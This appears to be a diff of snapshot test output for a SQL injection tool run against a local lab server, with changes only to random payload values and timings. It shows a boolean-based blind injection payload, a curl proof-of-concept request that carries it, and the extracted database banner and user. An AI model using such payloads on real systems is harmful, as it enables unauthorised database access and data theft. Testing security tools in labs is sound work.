@@ -5,10 +5,10 @@ $ sqlex -u 'http://127.0.0.1:8000/pg/product?id=1' -t B -b --flush-session --thr
   Backend  : PostgreSQL
   Technique: boolean-based blind
   Title    : AND boolean-based blind - WHERE or HAVING clause
-  Payload  :  AND 08720=8720
+  Payload  :  AND 02644=2644
   Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
 
-[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/product?id=1%20AND%2008720%3D8720'
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/pg/product?id=1%20AND%2002644%3D2644'
 
 [INFO] banner: 'PostgreSQL 16.14 on x86_64-pc-linux-musl, compiled by gcc (Alpine 15.2.0) 15.2.0, 64-bit'
 [INFO] current user: 'lab'
@@ -39,6 +39,6 @@ $ sqlex -u 'http://127.0.0.1:8000/pg/product?id=1' -t B -b --flush-session --thr
 +----+---------------+--------------+-------------------+-------+
 [INFO] data saved to CSV under session directory
 
-[STATS] 2368 requests in 9.3s
+[STATS] 2368 requests in 9.4s
 
-[exit=0] [wall=9.3s]
+[exit=0] [wall=9.5s]
